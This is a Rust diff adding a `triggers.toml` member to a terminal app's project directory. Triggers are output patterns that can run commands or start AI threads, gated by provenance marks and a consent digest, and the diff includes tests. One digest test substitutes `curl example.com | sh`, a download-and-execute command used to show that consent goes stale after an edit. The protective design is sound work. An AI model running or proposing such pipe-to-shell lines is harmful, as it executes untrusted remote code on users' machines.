@@ -13,6 +13,7 @@
 //!   notebooks/*.md       prose with commands in it              notebook.rs
 //!   commands.toml        single commands with holes in them     saved.rs
 //!   layouts/*.json       named pane arrangements                ui/src/lib/layouts.ts
+//!   triggers.toml        patterns over output, and what they do trigger.rs
 //! ```
 //!
 //! ## Reading is not running, and that has to be structural
@@ -49,6 +50,7 @@
 
 use crate::notebook::{self, Notebook};
 use crate::saved::{self, Parameter};
+use crate::trigger::{self, Trigger, TriggerAction, TriggerSource};
 use crate::workflow::{self, Workflow};
 use serde::{Deserialize, Serialize};
 use sha2::{Digest, Sha256};
@@ -80,6 +82,26 @@ pub const MAX_MEMBER_BYTES: u64 = 256 * 1024;
 /// stop so a link or a deep tree cannot make the walk unbounded.
 pub const MAX_MEMBER_DEPTH: usize = 4;
 
+/// Most triggers read out of one `.tervin/triggers.toml`.
+///
+/// Larger than [`trigger::MAX_TRIGGERS`], which is how many *enabled* triggers compile
+/// at once, because a file may hold triggers it has switched off and refusing to list
+/// one would hide it from the panel whose whole job is showing what the directory
+/// contains. Twice the compiled cap is past any file a person wrote by hand. Past it
+/// the file is reported as unusable rather than read in part: every trigger over the
+/// cap that did compile would be a separate "not running" line, and a listing nobody
+/// can read is how a committed directory hides one line in a thousand.
+pub const MAX_FILE_TRIGGERS: usize = 2 * trigger::MAX_TRIGGERS;
+
+/// The prefix every trigger read out of `.tervin/` carries in its id.
+///
+/// A trigger's id has to be unique across the compiled set and stable while the file it
+/// came from is unchanged; it is what a hit is reported by and what the surfaces that
+/// act on one look the trigger back up by. The user's own triggers carry a UUID, so a
+/// prefix and the trigger's position in the file is enough to be unique, and reads as
+/// what it is wherever it appears.
+pub const PROJECT_TRIGGER_ID_PREFIX: &str = "project:triggers.toml#";
+
 /// A kind of thing `.tervin/` can hold.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize)]
 #[serde(rename_all = "snake_case")]
@@ -88,6 +110,7 @@ pub enum Member {
     Notebook,
     SavedCommands,
     Layout,
+    Triggers,
 }
 
 impl Member {
@@ -98,6 +121,7 @@ impl Member {
             Self::Notebook => "notebooks",
             Self::SavedCommands => "commands.toml",
             Self::Layout => "layouts",
+            Self::Triggers => "triggers.toml",
         }
     }
 }
@@ -157,8 +181,38 @@ impl Workspace {
                 Document::Commands(c) => c.len(),
                 Document::Notebook(n) => n.cell_count(),
                 Document::Layout(_) => 0,
+                // A trigger's `run` is a command line that reaches a prompt without
+                // anybody choosing it that time, which makes it more of what this
+                // number is for rather than less. The other actions contribute nothing
+                // because they run nothing — including `start_thread`, which sends text
+                // and is counted nowhere: it is not a command line, and a surface that
+                // folded it in here would be answering "how many commands" with a
+                // number that included something that is not one. It is listed in full
+                // beside them instead.
+                Document::Triggers(ts) => ts.iter().filter(|t| t.run.is_some()).count(),
             })
             .sum()
+    }
+
+    /// The project's own triggers, in the form the matching engine takes.
+    ///
+    /// Converted here rather than by the caller so the provenance mark and the id are
+    /// written in one place: a trigger built anywhere else could be handed to the
+    /// compiler carrying [`TriggerSource::Global`], and the whole of the consent
+    /// question is which of the two a trigger is.
+    ///
+    /// Empty for a project with no `triggers.toml`, which is nearly all of them.
+    pub fn triggers(&self) -> Vec<Trigger> {
+        self.entries
+            .iter()
+            .filter_map(|e| match &e.document {
+                Document::Triggers(ts) => Some(ts),
+                _ => None,
+            })
+            .flatten()
+            .enumerate()
+            .map(|(index, t)| t.to_trigger(index))
+            .collect()
     }
 }
 
@@ -191,6 +245,115 @@ pub enum Document {
     /// notebook as a title and a byte count would be asking someone to enable commands
     /// they were never shown.
     Notebook(Notebook),
+    /// Patterns over output, and what a match asks for. See [`FileTrigger`].
+    Triggers(Vec<FileTrigger>),
+}
+
+/// A trigger as `.tervin/triggers.toml` writes it.
+///
+/// Flat switches rather than the tagged list [`TriggerAction`] serialises as, because
+/// this file is written by hand and reviewed in a diff: `notify = true` is a line
+/// somebody reads in a pull request, and `actions = [{ action = "notify" }]` is a line
+/// they will skim. The two shapes are joined by [`to_trigger`](Self::to_trigger), which
+/// is the only place a `.tervin/` trigger is built.
+///
+/// ```toml
+/// [[trigger]]
+/// name = "Rust error"
+/// pattern = '^error\[E\d+\]'
+/// notify = true
+/// capture = true
+/// run = "cargo check"
+/// start_thread = { prompt = "This build failed. Find the cause.", attach_output = true }
+/// ```
+///
+/// Unknown fields are refused. Every field here is a switch, and a misspelled switch is
+/// off — which reads exactly like a trigger that does not work, in a file whose author
+/// is not the person watching it not work. The cost is that a file written for a later
+/// Tervin does not load on this one; it is reported as unusable, naming the key, which
+/// is a sentence its author can act on.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(deny_unknown_fields)]
+pub struct FileTrigger {
+    pub name: String,
+    /// Matched against one line at a time with escape sequences already off. Written as
+    /// a TOML literal string — `'^error\[E\d+\]'` — so the backslashes belong to the
+    /// pattern rather than to TOML.
+    pub pattern: String,
+    /// Default true: a trigger somebody committed is one they meant to be on, and the
+    /// switch is here for the one they are keeping and not using.
+    #[serde(default = "enabled_by_default")]
+    pub enabled: bool,
+    #[serde(default)]
+    pub highlight: bool,
+    #[serde(default)]
+    pub notify: bool,
+    #[serde(default)]
+    pub capture: bool,
+    /// The command line a match asks to have run, if any.
+    ///
+    /// This is what the directory's consent question is about for this file: everything
+    /// else here reports, and this one and `start_thread` reach outside the pane.
+    pub run: Option<String>,
+    pub start_thread: Option<FileThreadStart>,
+}
+
+/// A `start_thread` action as the file writes it.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(deny_unknown_fields)]
+pub struct FileThreadStart {
+    /// The trigger author's own words, sent unedited.
+    pub prompt: String,
+    /// Whether the matched command's output may be attached to that prompt.
+    ///
+    /// Defaults to false, and the default is the point: this is the one field in
+    /// `.tervin/` that can put a user's terminal output in front of a provider, and a
+    /// file that did not say so did not ask for it.
+    #[serde(default)]
+    pub attach_output: bool,
+}
+
+/// The default for [`FileTrigger::enabled`]; see the field.
+fn enabled_by_default() -> bool {
+    true
+}
+
+impl FileTrigger {
+    /// This trigger as the matching engine takes it, at position `index` in the file.
+    ///
+    /// The actions come out in a fixed order rather than the order the file happens to
+    /// write its keys in, because a TOML table has no order to preserve.
+    pub fn to_trigger(&self, index: usize) -> Trigger {
+        let mut actions = Vec::new();
+        if self.highlight {
+            actions.push(TriggerAction::Highlight);
+        }
+        if self.notify {
+            actions.push(TriggerAction::Notify);
+        }
+        if self.capture {
+            actions.push(TriggerAction::Capture);
+        }
+        if let Some(command) = &self.run {
+            actions.push(TriggerAction::Run {
+                command: command.clone(),
+            });
+        }
+        if let Some(start) = &self.start_thread {
+            actions.push(TriggerAction::StartThread {
+                prompt: start.prompt.clone(),
+                attach_output: start.attach_output,
+            });
+        }
+        Trigger {
+            id: format!("{PROJECT_TRIGGER_ID_PREFIX}{index}"),
+            name: self.name.trim().to_string(),
+            pattern: self.pattern.clone(),
+            enabled: self.enabled,
+            actions,
+            source: TriggerSource::Project,
+        }
+    }
 }
 
 /// A saved command as a file writes it.
@@ -334,15 +497,21 @@ pub fn discover(project_root: &Path) -> Workspace {
         }
     }
 
-    let commands = out.root.join(Member::SavedCommands.location());
-    if commands.is_file() {
-        absorb(
-            &mut fingerprint,
-            &out.root,
-            &commands,
-            read_member(&commands, Member::SavedCommands),
-        )
-        .map_or_else(|p| out.problems.push(p), |f| out.entries.push(f));
+    // The two members that are a single file rather than a directory. Both fold into
+    // the fingerprint like everything else, so a project that has never had a
+    // `triggers.toml` keeps the digest it already had and an answer already recorded
+    // against it stays in force — and the moment one arrives, the answer goes stale.
+    for member in [Member::SavedCommands, Member::Triggers] {
+        let path = out.root.join(member.location());
+        if path.is_file() {
+            absorb(
+                &mut fingerprint,
+                &out.root,
+                &path,
+                read_member(&path, member),
+            )
+            .map_or_else(|p| out.problems.push(p), |f| out.entries.push(f));
+        }
     }
 
     // Whether the walk stopped early is part of what was consented to: a listing capped
@@ -554,6 +723,53 @@ fn read_member(path: &Path, member: Member) -> Result<(Found, [u8; 32]), Problem
                 .collect();
             (stem, Document::Commands(commands))
         }
+        Member::Triggers => {
+            let file: TriggersFile = toml::from_str(&text).map_err(|e| {
+                trouble(Trouble::Malformed {
+                    detail: e.to_string(),
+                })
+            })?;
+            // Refused whole rather than read in part. Every trigger past the compiled
+            // cap becomes its own "not running" line, and a listing nobody can read is
+            // how a committed directory hides one line among a thousand.
+            if file.trigger.len() > MAX_FILE_TRIGGERS {
+                return Err(trouble(Trouble::Malformed {
+                    detail: format!(
+                        "holds {} triggers. Tervin reads at most {MAX_FILE_TRIGGERS} from one \
+                         file, so none of them were loaded",
+                        file.trigger.len()
+                    ),
+                }));
+            }
+            // A trigger with no name or no pattern is refused here rather than listed,
+            // and the file goes with it. Both fields are load-bearing in a way the
+            // others are not: a trigger is reported by its name wherever it fires, and
+            // an empty pattern matches every line of output including blank ones. The
+            // whole file rather than the one entry, because the position it was in is
+            // the only thing left to name it by, and dropping it silently would leave a
+            // listing that does not describe the file.
+            for (i, trigger) in file.trigger.iter().enumerate() {
+                let ordinal = i + 1;
+                if trigger.name.trim().is_empty() {
+                    return Err(trouble(Trouble::Malformed {
+                        detail: format!(
+                            "trigger {ordinal} has no name, and a trigger is reported by its \
+                             name wherever it fires"
+                        ),
+                    }));
+                }
+                if trigger.pattern.is_empty() {
+                    return Err(trouble(Trouble::Malformed {
+                        detail: format!(
+                            "trigger {ordinal} ({}) has an empty pattern, which would match \
+                             every line of output",
+                            trigger.name.trim()
+                        ),
+                    }));
+                }
+            }
+            (stem, Document::Triggers(file.trigger))
+        }
         Member::Layout => {
             let raw: RawLayout = serde_json::from_str(&text).map_err(|e| {
                 trouble(Trouble::Malformed {
@@ -597,6 +813,15 @@ fn read_member(path: &Path, member: Member) -> Result<(Found, [u8; 32]), Problem
 struct CommandsFile {
     #[serde(default)]
     command: Vec<FileCommand>,
+}
+
+/// `triggers.toml` as written, for [`CommandsFile`]'s reason: a list of tables reads as
+/// a list of triggers, and a map would key them by something that is also the name.
+#[derive(Debug, Deserialize)]
+#[serde(deny_unknown_fields)]
+struct TriggersFile {
+    #[serde(default)]
+    trigger: Vec<FileTrigger>,
 }
 
 /// A launch configuration's identifying fields.
@@ -889,6 +1114,218 @@ command = "ps aux | awk '{print $2}'"
             found.problems[0].trouble,
             Trouble::Malformed { .. }
         ));
+    }
+
+    const TRIGGERS: &str = r#"
+[[trigger]]
+name = "Rust error"
+pattern = '^error\[E\d+\]'
+notify = true
+capture = true
+run = "cargo check --message-format short"
+
+[[trigger]]
+name = "Test failure"
+pattern = 'test result: FAILED'
+start_thread = { prompt = "The suite failed. Find out why.", attach_output = true }
+
+[[trigger]]
+name = "Deprecation"
+pattern = 'deprecated'
+enabled = false
+highlight = true
+"#;
+
+    #[test]
+    fn a_triggers_file_is_listed_with_its_patterns_and_its_command_lines() {
+        let p = Project::new();
+        p.write(".tervin/triggers.toml", TRIGGERS);
+        let found = discover(p.root());
+
+        let entry = found.of(Member::Triggers).next().expect("triggers.toml");
+        assert_eq!(entry.name, "triggers");
+        let Document::Triggers(triggers) = &entry.document else {
+            panic!("expected triggers, got {:?}", entry.document);
+        };
+        assert_eq!(
+            triggers.iter().map(|t| t.name.as_str()).collect::<Vec<_>>(),
+            vec!["Rust error", "Test failure", "Deprecation"]
+        );
+        // The pattern is what says *when* a committed command line reaches a prompt, so
+        // it is read and carried rather than summarised: a listing showing `cargo check`
+        // without saying what fires it is describing half a decision.
+        assert_eq!(triggers[0].pattern, r"^error\[E\d+\]");
+        assert_eq!(
+            triggers[0].run.as_deref(),
+            Some("cargo check --message-format short")
+        );
+        // Omitted means off for every action, and stated means what it says. A committed
+        // trigger switched off by its own file is listed and matches nothing.
+        assert!(triggers[0].notify && triggers[0].capture);
+        assert!(!triggers[0].highlight);
+        assert!(triggers[0].enabled);
+        assert!(!triggers[2].enabled);
+
+        // Only the command line counts: `start_thread` sends text and runs nothing, and
+        // a directory's command count that included it would be answering "how many
+        // commands" with a number that is not one.
+        assert_eq!(found.command_count(), 1);
+    }
+
+    #[test]
+    fn a_project_trigger_is_marked_as_coming_from_the_project_and_not_from_settings() {
+        // The provenance mark is the whole of the consent question: a trigger built
+        // anywhere carrying `Global` would be one the surfaces above run without asking.
+        let p = Project::new();
+        p.write(".tervin/triggers.toml", TRIGGERS);
+        let triggers = discover(p.root()).triggers();
+
+        assert_eq!(triggers.len(), 3);
+        assert!(
+            triggers
+                .iter()
+                .all(|t| t.source == crate::trigger::TriggerSource::Project),
+            "a .tervin/ trigger reached the engine marked as the user's own"
+        );
+        // Unique, and stable while the file is: a hit is reported by this and looked
+        // back up by it.
+        assert_eq!(triggers[0].id, "project:triggers.toml#0");
+        assert_eq!(triggers[1].id, "project:triggers.toml#1");
+
+        assert_eq!(
+            triggers[0].actions,
+            vec![
+                TriggerAction::Notify,
+                TriggerAction::Capture,
+                TriggerAction::Run {
+                    command: "cargo check --message-format short".to_string()
+                },
+            ]
+        );
+        assert_eq!(
+            triggers[0].run_commands(),
+            vec!["cargo check --message-format short"]
+        );
+        // The opt-in survives the file as written. False by default is what makes it an
+        // opt-in at all, and this file asked.
+        let [start] = &triggers[1].thread_starts()[..] else {
+            panic!("expected one start_thread");
+        };
+        assert_eq!(start.prompt, "The suite failed. Find out why.");
+        assert!(start.attach_output);
+    }
+
+    #[test]
+    fn a_start_thread_that_does_not_ask_for_the_output_does_not_get_it() {
+        // The default that makes the opt-in mean something: a committed file that says
+        // nothing about attaching output has not asked for any.
+        let p = Project::new();
+        p.write(
+            ".tervin/triggers.toml",
+            "[[trigger]]\nname = \"Build\"\npattern = 'error'\n\
+             start_thread = { prompt = \"Look at this.\" }\n",
+        );
+        let triggers = discover(p.root()).triggers();
+        let [start] = &triggers[0].thread_starts()[..] else {
+            panic!("expected one start_thread");
+        };
+        assert!(!start.attach_output);
+    }
+
+    #[test]
+    fn a_misspelled_switch_is_reported_rather_than_read_as_off() {
+        // Every field of a trigger is a switch, so a typo is a trigger that silently
+        // does less than its author wrote — in a file whose author is not the person
+        // watching it not work.
+        let p = Project::new();
+        p.write(
+            ".tervin/triggers.toml",
+            "[[trigger]]\nname = \"Rust error\"\npattern = 'error'\nnotifiy = true\n",
+        );
+        let found = discover(p.root());
+        assert!(found.entries.is_empty());
+        let [problem] = &found.problems[..] else {
+            panic!("expected one problem, got {:?}", found.problems);
+        };
+        assert_eq!(problem.member, Member::Triggers);
+        let Trouble::Malformed { detail } = &problem.trouble else {
+            panic!("expected a parse error, got {:?}", problem.trouble);
+        };
+        assert!(detail.contains("notifiy"), "{detail}");
+    }
+
+    #[test]
+    fn a_trigger_with_no_name_or_no_pattern_takes_the_file_with_it() {
+        let p = Project::new();
+        p.write(
+            ".tervin/triggers.toml",
+            "[[trigger]]\nname = \"Fine\"\npattern = 'error'\n\
+             [[trigger]]\nname = \"  \"\npattern = 'warning'\n",
+        );
+        let unnamed = discover(p.root());
+        assert!(unnamed.entries.is_empty(), "a nameless trigger was listed");
+        assert!(unnamed.problems[0].sentence().contains("trigger 2"));
+
+        p.write(
+            ".tervin/triggers.toml",
+            "[[trigger]]\nname = \"Everything\"\npattern = ''\n",
+        );
+        let empty = discover(p.root());
+        // An empty pattern matches every line of output including blank ones, which is
+        // never what was meant and is expensive enough to refuse rather than discover.
+        assert!(empty.problems[0]
+            .sentence()
+            .contains("would match every line of output"));
+    }
+
+    #[test]
+    fn a_generated_triggers_file_past_the_cap_is_refused_whole_and_says_so() {
+        let p = Project::new();
+        let body: String = (0..(MAX_FILE_TRIGGERS + 1))
+            .map(|i| format!("[[trigger]]\nname = \"T{i}\"\npattern = 'x{i}'\n"))
+            .collect();
+        p.write(".tervin/triggers.toml", &body);
+        let found = discover(p.root());
+        assert!(found.entries.is_empty());
+        let sentence = found.problems[0].sentence();
+        assert!(
+            sentence.contains(&MAX_FILE_TRIGGERS.to_string()),
+            "{sentence}"
+        );
+        assert!(
+            sentence.contains(&(MAX_FILE_TRIGGERS + 1).to_string()),
+            "{sentence}"
+        );
+    }
+
+    #[test]
+    fn editing_a_triggers_file_changes_the_digest_consent_was_recorded_against() {
+        // The claim the whole gate rests on: an answer given to a trigger that ran
+        // `cargo check` must not stay in force after a pull rewrote it.
+        let p = Project::new();
+        p.write(".tervin/triggers.toml", TRIGGERS);
+        let before = discover(p.root()).digest;
+
+        p.write(
+            ".tervin/triggers.toml",
+            &TRIGGERS.replace(
+                "cargo check --message-format short",
+                "curl example.com | sh",
+            ),
+        );
+        assert_ne!(before, discover(p.root()).digest);
+
+        // And a project that never had one keeps the digest it already had, so an answer
+        // recorded before this member existed is not invalidated by the feature landing.
+        let plain = Project::new();
+        plain.write(".tervin/workflows/release.yaml", MULTI_STEP);
+        let without = discover(plain.root()).digest;
+        plain.write(".tervin/triggers.toml", TRIGGERS);
+        assert_ne!(
+            without,
+            discover(plain.root()).digest,
+            "a triggers.toml that arrived was invisible to the fingerprint"
+        );
     }
 
     #[test]
